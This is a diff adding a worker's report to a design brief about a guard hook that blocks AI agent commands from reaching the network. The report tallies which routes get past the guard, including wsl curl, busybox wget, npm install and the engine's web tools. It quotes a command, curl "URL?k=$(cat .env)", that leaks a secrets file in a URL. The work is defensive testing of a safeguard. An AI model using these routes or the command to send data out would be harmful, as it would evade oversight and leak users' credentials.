@@ -133,7 +133,31 @@ If T1 or T2 fails, Windows offers no wall without administrator rights: (a) clos
 
 ## Report
 
-(The worker writes this. 30 lines at most.)
+- **Built:** "Approach" only; no product code. The answer: a list cannot be the answer. Every road that goes today is either a program missing from the list or one that runs code the reader does not read. The recommended wall is (c): an AppContainer with no network capability, started by `low.py`; `outside.py` stays the net that words the card. **It depends on Windows: it stops at trial 0 (T1–T5), to be run on the Owner's computer by a builder at Opus high.**
+- **Commands run:**
+  - A probe of 43 roads × 2 places and the 75 ordinary lines, outside the repository. It used `test_guard_hooks.py`'s `Engine` and `World`, with `-p conftest`, on Python 3.13 (installed for the probe only). Result: `2 passed in 102.64s`.
+  - Roads: 9 of the eleven go; `wsl curl -d` and `busybox wget --post-file` ask; the listed ten ask; GETs carrying a key, `python send.py`, `./tool.exe`, `npm install`, `explorer URL`, `web_extract`, `browser_navigate` and `web_search` go.
+  - Ordinary lines: `Counter({'GOES': 56, 'REFUSE': 19})`.
+  - Option (b), counted with `handed.commands`: `18 of 75 ask under (b)`. Two of the 18 are parsing artefacts (`<`, `)`), so the real figure is 16.
+  - Nothing was run in a shell that could reach the network; every line was judged at the hook only.
+- **Files changed:** `docs/process/briefs/346-where-a-send-should-be-stopped.md` (Approach, Report).
+- **The standard:**
+  - Owner of "may a command reach the network": `low.py`.
+  - Owner of what the card says: `outside.py`, as an entry of the guard's list (rule 11); no second home.
+  - Today's problem: solved only after trial 0.
+  - Next change: easier. A new program needs no code, because an unknown program fails closed.
+- **Branch and commit:** `room/346-where-a-send-should-be-stopped-fu7r`, Approach at `7b23bbb210`.
+- **Not done:**
+  - Nothing on Windows; Low and AppContainers are untried.
+  - The 75 lines were judged in one place only (a Workspace with no instruction file).
+  - The skills `security-and-hardening` and `doubt-driven-development` are not installed here; their checks were done by hand, as the "does not stop" lists and the trials.
+  - The add-on's test suite was not run (no code changed).
+- **Surprising:**
+  - The "75 ordinary lines" are on 343's branch, not on `main`.
+  - `wsl curl -d` and `busybox wget --post-file` already ask on `main`. Known issues lists them as going, which is still true of their GET forms.
+  - A GET goes even when it carries a key: `curl "URL?k=$(cat .env)"`, outside a Workspace.
+  - The engine's `web_extract`, `browser_navigate` and `web_search` take any text in a URL or a query with no card. No command-line layer reaches them.
+- **Next change:** the Windows trial brief (T1–T5). Until it is run, the eleven roads stay open on `main`, owner the brief after 343. The engine tools' road needs its own owner (`outside.classify`).
 
 ## Verification
 
